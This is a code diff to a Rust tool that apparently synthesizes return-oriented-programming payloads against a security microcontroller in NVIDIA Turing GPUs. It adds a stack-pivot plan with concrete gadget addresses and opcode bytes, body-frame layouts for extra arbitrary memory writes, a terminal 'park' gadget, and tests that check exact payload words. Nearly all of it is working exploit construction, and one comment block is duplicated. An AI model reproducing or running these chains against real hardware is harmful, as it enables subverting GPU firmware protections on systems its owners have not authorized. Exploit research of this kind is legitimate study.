@@ -36,6 +36,8 @@ pub struct Geometry {
     pub gad_teardown: u32,
     /// the post-teardown token
     pub gad_token: u32,
+    /// the park (self-loop) gadget - the walk's terminal
+    pub gad_park: u32,
     pub tail_base: u32,
     pub tail: TailBlock,
     pub token_value: u32,
@@ -84,6 +86,7 @@ impl Geometry {
             gad_write: 0x10B9,
             gad_teardown: 0x7C43,
             gad_token: 0xCBD,
+            gad_park: 0x7EA4,
             tail_base: 0xFF80,
             token_value: 0xFFFF, // main_sp + 0xF
             scratch_1700: 7,
@@ -123,6 +126,7 @@ impl Geometry {
     pub fn tu11x() -> Self {
         let mut g = Self::tu102();
         g.tail.b6c = 0x7E9A; // park
+        g.gad_park = 0x7E9A;
         g
     }
 }
@@ -140,18 +144,11 @@ pub fn synth(writes: &[(u32, u32)], geo: &Geometry) -> Vec<u8> {
         assert!(off + 4 <= geo.payload_size, "put {dmem:#x} outside the image");
         p[off..off + 4].copy_from_slice(&v.to_le_bytes());
     };
+    fill_scratch_and_live(&mut put, geo, writes[0]);
 
-    // scratch
-    put(0x1700, geo.scratch_1700);
-
-    // live frame (the waiter's): r3 slot = guard, r1 = value, r0 = addr,
-    // the return slot = the first gadget
-    let lf = geo.live_frame;
-    put(lf, geo.guard);
-    put(lf + 8, writes[0].1);
-    put(lf + 0xC, writes[0].0);
-    put(lf + 0x14, geo.gad_write);
-
+    // chain frames: frame i carries write i+1's operands and the gadget
+    // that leads to it; the last frame's gadget = the teardown, patched
+    // to the post-teardown token
     // chain frames: frame i carries write i+1's operands and the gadget
     // that leads to it; the last frame's gadget = the teardown, patched
     // to the post-teardown token
@@ -202,6 +199,136 @@ pub fn synth(writes: &[(u32, u32)], geo: &Geometry) -> Vec<u8> {
 
     // main frame scratch
     put(geo.main_sp + 8, 0);
+
+    p
+}
+
+/// fill + scratch + live frame — shared by synth() and synth_pivot().
+fn fill_scratch_and_live(put: &mut dyn FnMut(u32, u32), geo: &Geometry, w0: (u32, u32)) {
+    // (the caller pre-filled the image; only the scratch + live frame here)
+    put(0x1700, geo.scratch_1700);
+    let lf = geo.live_frame;
+    put(lf, geo.guard);
+    put(lf + 8, w0.1);
+    put(lf + 0xC, w0.0);
+    put(lf + 0x14, geo.gad_write);
+}
+
+/// Pivot chain plan (Turing frame grammar, docs/pivot-research.md §3).
+///
+/// The stock grammar's 2-write window bound comes from the walk living
+/// entirely between live_frame and tail_base. The pivot relocates the walk
+/// into the DMA-covered payload body: the LAST window frame's gadget slot
+/// points at an `mpopaddret $rN BIGIMM` gadget instead of the teardown —
+/// its pops clobber r0..rN (so the first body write's operands MUST be
+/// re-provided by body frame 0), sp jumps into the body, and the body
+/// frames use the stock shape consumed by a small-imm body epilogue.
+pub struct PivotPlan {
+    /// writes[0..split] stay in the window frames (>= 1; < writes.len())
+    pub split: usize,
+    /// the sp-rewriting gadget at the last window frame's pc slot
+    pub pivot_gadget: u32,
+    /// its register count (pop width = 4 * (regs)) and signed sp offset
+    pub pivot_regs: u32,
+    pub pivot_imm: i32,
+    /// the small-imm epilogue that consumes each body frame
+    pub body_epilogue: u32,
+    pub body_regs: u32,
+    pub body_imm: i32,
+}
+
+impl PivotPlan {
+    /// TU102 census gadgets (2026-11-30, first-insn entries):
+    /// pivot = 0x083da `mpopaddret $r8 -0x4100` (bytes fb 83 00 bf),
+    /// body epilogue = 0x00b99 `mpopaddret $r3 0x4` (11 sites, stock
+    /// frame shape: stride 0x18, pc slot at base+0x14).
+    pub fn tu102_default(split: usize) -> Self {
+        PivotPlan {
+            split,
+            pivot_gadget: 0x0008_3DA,
+            pivot_regs: 8,
+            pivot_imm: -0x4100,
+            body_epilogue: 0x0000_B99,
+            body_regs: 3,
+            body_imm: 4,
+        }
+    }
+}
+
+/// Body frame geometry derived from the plan + family geometry.
+struct BodyLayout {
+    landing: u32,
+    base: u32,
+    stride: u32,
+}
+
+fn body_layout(geo: &Geometry, plan: &PivotPlan, writes: &[(u32, u32)]) -> BodyLayout {
+    assert!(plan.split >= 1, "pivot split must be >= 1 (live frame is a write)");
+    assert!(
+        plan.split < writes.len(),
+        "pivot split must leave at least one write for the body (split {} of {})",
+        plan.split,
+        writes.len()
+    );
+    // the pivot gadget executes with sp = the frame AFTER the last window
+    // frame (every gadget inherits sp = its frame base + stride)
+    let sp_at_pivot = geo.chain_base + (plan.split as u32 - 1) * geo.stride + geo.stride;
+    let landing = (sp_at_pivot as i64 + 4 * (plan.pivot_regs as i64 + 1) + plan.pivot_imm as i64)
+        as u32;
+    let base = landing + 4;
+    let stride = (4 * (plan.body_regs as i64 + 1) + plan.body_imm as i64 + 4) as u32;
+    // body frames + the park carrier must stay inside the DMA-covered body,
+    // clear of the window/tail and the known live low-DMEM areas
+    let end = base + ((writes.len() - plan.split) as u32) * stride + stride;
+    assert!(
+        landing >= 0x1800 && end <= 0xFF30,
+        "body frames [{base:#x}..{end:#x}) outside the usable body 0x1800..0xFF30 - \
+         pick a different pivot gadget/split",
+        base = base,
+        end = end
+    );
+    BodyLayout { landing, base, stride }
+}
+
+/// Synthesize the pivot payload: the stock window shape for writes[..split]
+/// (live frame + chain frames, last pc slot = the pivot gadget), body
+/// frames for writes[split..] laid at the landing, ending in a park frame.
+/// The stock tail block is still written (its words are the pivot pops'
+/// register sources; unreached otherwise).
+pub fn synth_pivot(writes: &[(u32, u32)], geo: &Geometry, plan: &PivotPlan) -> Vec<u8> {
+    let body = body_layout(geo, plan, writes);
+    // reuse the stock window shape for writes[..split]: synth() puts the
+    // live frame, the chain frames, the tail block and the token patch —
+    // the token patch is overwritten below with the pivot gadget.
+    let mut p = synth(&writes[..plan.split], geo);
+    let mut put = |dmem: u32, v: u32| {
+        let off = (dmem - geo.copy_base) as usize;
+        assert!(off + 4 <= geo.payload_size, "put {dmem:#x} outside the image");
+        p[off..off + 4].copy_from_slice(&v.to_le_bytes());
+    };
+
+    // last window frame: pc slot = pivot gadget (replaces the token patch);
+    // its operand slots stay fill - the pivot pops clobber r0..rN anyway,
+    // the first body write's operands come from body frame 0
+    let exit_frame = geo.chain_base + (plan.split as u32 - 1) * geo.stride;
+    put(exit_frame + 0x14, plan.pivot_gadget);
+
+    // landing slot -> the body epilogue (consumes body frame 0 with its
+    // operand slots; the pivot landed with sp = landing + 4)
+    put(body.landing, plan.body_epilogue);
+
+    // body frames: frame i carries writes[split + i]'s operands and
+    // gad_write; the frame after the last write carries park
+    for (i, w) in writes[plan.split..].iter().enumerate() {
+        let b = body.base + (i as u32) * body.stride;
+        put(b, geo.guard);
+        put(b + 8, w.1);
+        put(b + 0xC, w.0);
+        put(b + 0x14, geo.gad_write);
+    }
+    let park_frame = body.base + ((writes.len() - plan.split) as u32) * body.stride;
+    put(park_frame, geo.guard);
+    put(park_frame + 0x14, geo.gad_park);
 
     p
 }
@@ -485,6 +612,63 @@ mod tests {
         assert_eq!(write_budget("ga102"), 1);
         assert_eq!(write_budget("ad102"), 4);
         assert_eq!(write_budget("gb20x"), 0); // no SEC2 carrier, not a family
+    }
+
+    #[test]
+    fn pivot_layout_split1_matches_the_frame_arithmetic() {
+        // docs/pivot-research.md section 3: window keeps write #0, the exit
+        // frame's pc slot carries the pivot gadget, the body re-provides
+        // write #1's operands (the pivot pops clobber r0..rN) and parks.
+        let writes = vec![(0x0040_9650u32, 0xffff_ffffu32), (0x001f_a828u32, 0u32)];
+        let geo = Geometry::tu102();
+        let plan = PivotPlan::tu102_default(1);
+        let p = synth_pivot(&writes, &geo, &plan);
+        let word = |dmem: u32| -> u32 {
+            let off = (dmem - 0x600) as usize;
+            u32::from_le_bytes(p[off..off + 4].try_into().unwrap())
+        };
+        // window: live frame unchanged (write #0 + the stock gadget)...
+        assert_eq!(word(0xFF38), 0x6140); // guard
+        assert_eq!(word(0xFF40), 0xffff_ffff); // w0 value
+        assert_eq!(word(0xFF44), 0x0040_9650); // w0 addr
+        assert_eq!(word(0xFF4C), 0x10B9); // stock write gadget
+        // ...frame0 keeps its shape but its pc slot = the pivot gadget
+        assert_eq!(word(0xFF50), 0x6140);
+        assert_eq!(word(0xFF5C), 0); // stock last-frame addr-slot zero
+        assert_eq!(word(0xFF64), 0x0008_3DA); // pivot (token replaced)
+        // landing: sp at pivot 0xFF68 + 36 pops - 0x4100 = 0xBE8C
+        assert_eq!(word(0xBE8C), 0x0000_B99); // body epilogue
+        // body frame 0 re-provides write #1's operands
+        assert_eq!(word(0xBE90), 0x6140); // guard
+        assert_eq!(word(0xBE98), 0); // w1 value
+        assert_eq!(word(0xBE9C), 0x001f_a828); // w1 addr
+        assert_eq!(word(0xBEA4), 0x10B9); // write gadget
+        // the frame after the last write parks the walk
+        assert_eq!(word(0xBEA8), 0x6140);
+        assert_eq!(word(0xBEBC), 0x7EA4); // park
+        // the tail block stays (its first words are the pivot pops' sources)
+        assert_eq!(word(0xFF80), 1);
+        assert_eq!(word(0xFF8C), 0);
+    }
+
+    #[test]
+    #[should_panic(expected = "pivot split must be >= 1")]
+    fn pivot_rejects_split_zero() {
+        let _ = synth_pivot(
+            &[(0x409650, 0xffff_ffff), (0x1fa828, 0)],
+            &Geometry::tu102(),
+            &PivotPlan::tu102_default(0),
+        );
+    }
+
+    #[test]
+    #[should_panic(expected = "at least one write for the body")]
+    fn pivot_rejects_split_all_writes() {
+        let _ = synth_pivot(
+            &[(0x409650, 0xffff_ffff)],
+            &Geometry::tu102(),
+            &PivotPlan::tu102_default(1),
+        );
     }
 
     #[test]
